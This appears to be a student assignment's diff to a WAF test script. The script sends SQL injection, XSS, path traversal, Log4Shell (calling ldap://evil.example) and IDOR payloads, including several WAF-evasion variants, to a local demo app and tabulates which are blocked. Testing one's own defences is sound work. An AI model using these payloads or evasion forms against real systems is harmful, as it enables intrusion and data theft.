@@ -1,38 +1,43 @@
 // Assignment 2, step 5: show an attack the WAF stops, then try the same idea in another form.
 // Run: node tests/waf-demo.mjs   (prints a table; used as evidence in the report)
-import { request } from './lib.mjs';
+// Logged in as alice, so a request that gets past the WAF reaches the real application logic.
+import { request, login, readEnv } from './lib.mjs';
+
+const env = readEnv();
+const { tokens } = await login('alice', env.DEMO_PASSWORD_ALICE);
+const auth = { Authorization: `Bearer ${tokens.access_token}` };
+const search = (from) => `/api/messages/search?from=${from}`;
+const enc = encodeURIComponent;
 
 const attempts = [
-  ['SQLi, classic',               '/api/messages/search?from=' + encodeURIComponent("alice' OR '1'='1' --")],
-  ['SQLi, UNION',                 '/api/messages/search?from=' + encodeURIComponent("x' UNION SELECT username,sub FROM users--")],
-  ['XSS, script tag',             '/?q=' + encodeURIComponent('<script>alert(document.cookie)</script>')],
-  ['XSS, event handler',          '/?q=' + encodeURIComponent('<img src=x onerror=alert(1)>')],
-  ['Path traversal',              '/js/..%2f..%2f..%2fetc%2fpasswd'],
-  ['Log4Shell-style',             '/?x=' + encodeURIComponent('${jndi:ldap://evil.example/a}')],
-  // Other forms of the same idea:
-  ['SQLi, case/comment obfuscated', '/api/messages/search?from=' + encodeURIComponent("alice'/**/oR/**/'a'='a")],
-  ['SQLi, in JSON body (POST)',   null],
-  ['Business-logic: other user id', '/api/messages/00000000-0000-0000-0000-000000000001'],
-  ['Huge line number (valid syntax)', null],
+  // [name, form, path or body]
+  ['SQLi', 'classic', { path: search(enc("alice' OR '1'='1' --")) }],
+  ['SQLi', 'UNION', { path: search(enc("x' UNION SELECT username,sub FROM users--")) }],
+  ['SQLi', 'comment-obfuscated', { path: search(enc("alice'/**/oR/**/'a'='a")) }],
+  ['SQLi', 'double URL-encoded', { path: search(enc(enc("alice' OR 1=1--"))) }],
+  ['SQLi', 'fullwidth quotes (Unicode)', { path: search(enc('alice＇ OR ＇1＇=＇1')) }],
+  ['SQLi', 'in JSON body (POST)', { body: { recipient: "bob'||(SELECT 1)||'", lineNumber: 1, ciphertext: 'A', mac: '0'.repeat(64) } }],
+  ['XSS', 'script tag', { path: '/?q=' + enc('<script>alert(document.cookie)</script>') }],
+  ['XSS', 'event handler', { path: '/?q=' + enc('<img src=x onerror=alert(1)>') }],
+  ['XSS', 'in ciphertext field (POST)', { body: { recipient: 'bob', lineNumber: 7, ciphertext: '<b>HI</b>', mac: '0'.repeat(64) } }],
+  ['Path traversal', 'encoded', { path: '/js/..%2f..%2f..%2fetc%2fpasswd' }],
+  ['Log4Shell', 'JNDI string', { path: '/?x=' + enc('${jndi:ldap://evil.example/a}') }],
+  ['Business logic', "other user's message id (IDOR)", { path: '/api/messages/00000000-0000-0000-0000-000000000001' }],
+  ['Business logic', 'forged MAC, valid syntax', { body: { recipient: 'bob', lineNumber: 99999, ciphertext: 'ABC', mac: '0'.repeat(64) } }],
 ];
 
 const rows = [];
-for (const [name, path] of attempts) {
-  let r;
-  if (name.startsWith('SQLi, in JSON')) {
-    r = await request('https://app.localhost/api/messages', {
-      method: 'POST', headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ recipient: "bob'||(SELECT 1)||'", lineNumber: 1, ciphertext: 'A', mac: '0'.repeat(64) }),
-    });
-  } else if (name.startsWith('Huge')) {
-    r = await request('https://app.localhost/api/messages', {
-      method: 'POST', headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ recipient: 'bob', lineNumber: 99999, ciphertext: 'A', mac: '0'.repeat(64) }),
-    });
-  } else {
-    r = await request(`https://app.localhost${path}`);
-  }
-  const by = r.status === 403 ? 'WAF (403)' : r.status === 401 ? 'API: no token (401)' : `app (${r.status})`;
-  rows.push({ attack: name, status: r.status, stoppedBy: by });
+for (const [attack, form, a] of attempts) {
+  const r = a.body
+    ? await request('https://app.localhost/api/messages', {
+      method: 'POST', headers: { ...auth, 'Content-Type': 'application/json' }, body: JSON.stringify(a.body),
+    })
+    : await request(`https://app.localhost${a.path}`, { headers: a.path.startsWith('/api/') ? auth : {} });
+  const stoppedBy = r.status === 403 ? 'WAF (CRS)'
+    : r.status === 400 ? 'app: input validation'
+      : r.status === 404 ? 'app: PDP / not found'
+        : r.status === 429 ? 'WAF: rate limit'
+          : `passed (${r.status})`;
+  rows.push({ attack, form, status: r.status, stoppedBy });
 }
 console.table(rows);
